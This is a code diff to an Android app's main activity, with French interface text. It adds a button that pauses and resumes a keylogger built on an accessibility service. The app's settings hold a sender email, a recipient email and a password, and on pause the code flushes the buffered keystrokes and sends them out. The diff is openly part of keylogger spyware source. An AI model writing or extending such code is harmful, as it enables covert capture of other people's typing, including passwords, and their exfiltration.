@@ -18,7 +18,7 @@ import java.util.List;
 public class MainActivity extends AppCompatActivity {
 
     private EditText etEmailFrom, etEmailTo, etPassword;
-    private Button btnSave, btnOpenAccessibility;
+    private Button btnSave, btnOpenAccessibility, btnToggleLogging;
     private TextView tvStatus;
 
     @Override
@@ -31,12 +31,14 @@ public class MainActivity extends AppCompatActivity {
         etPassword = findViewById(R.id.et_password);
         btnSave = findViewById(R.id.btn_save);
         btnOpenAccessibility = findViewById(R.id.btn_accessibility);
+        btnToggleLogging = findViewById(R.id.btn_toggle_logging);
         tvStatus = findViewById(R.id.tv_status);
 
         loadSettings();
 
         btnSave.setOnClickListener(v -> saveSettings());
         btnOpenAccessibility.setOnClickListener(v -> openAccessibilitySettings());
+        btnToggleLogging.setOnClickListener(v -> toggleLogging());
     }
 
     @Override
@@ -76,6 +78,24 @@ public class MainActivity extends AppCompatActivity {
         startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
     }
 
+    private void toggleLogging() {
+        if (KeyLoggerService.getInstance() == null) {
+            Toast.makeText(this, "Service d'accessibilité non démarré", Toast.LENGTH_SHORT).show();
+            return;
+        }
+
+        if (KeyLoggerService.loggingEnabled) {
+            // Désactive le logging et flush le buffer restant
+            KeyLoggerService.loggingEnabled = false;
+            KeyLoggerService.getInstance().flushAndSend();
+            Toast.makeText(this, "KeyLogger ARRÊTÉ — plus aucun enregistrement", Toast.LENGTH_LONG).show();
+        } else {
+            KeyLoggerService.loggingEnabled = true;
+            Toast.makeText(this, "KeyLogger REPRIS — enregistrement actif", Toast.LENGTH_LONG).show();
+        }
+        updateStatus();
+    }
+
     private void updateStatus() {
         android.view.accessibility.AccessibilityManager am = 
             (android.view.accessibility.AccessibilityManager) getSystemService(Context.ACCESSIBILITY_SERVICE);
@@ -95,8 +115,15 @@ public class MainActivity extends AppCompatActivity {
             }
         }
 
-        tvStatus.setText(isAccessibilityEnabled ? 
-            "✅ Keylogger ACTIF" : 
-            "❌ Keylogger INACTIF - Activez le service d'accessibilité");
+        if (!isAccessibilityEnabled) {
+            tvStatus.setText("❌ Keylogger INACTIF - Activez le service d'accessibilité");
+            btnToggleLogging.setText("⏸ Arrêter le KeyLogger");
+        } else if (!KeyLoggerService.loggingEnabled) {
+            tvStatus.setText("⏸ Keylogger EN PAUSE (service actif, logging désactivé)");
+            btnToggleLogging.setText("▶ Reprendre le KeyLogger");
+        } else {
+            tvStatus.setText("✅ Keylogger ACTIF");
+            btnToggleLogging.setText("⏸ Arrêter le KeyLogger");
+        }
     }
 }
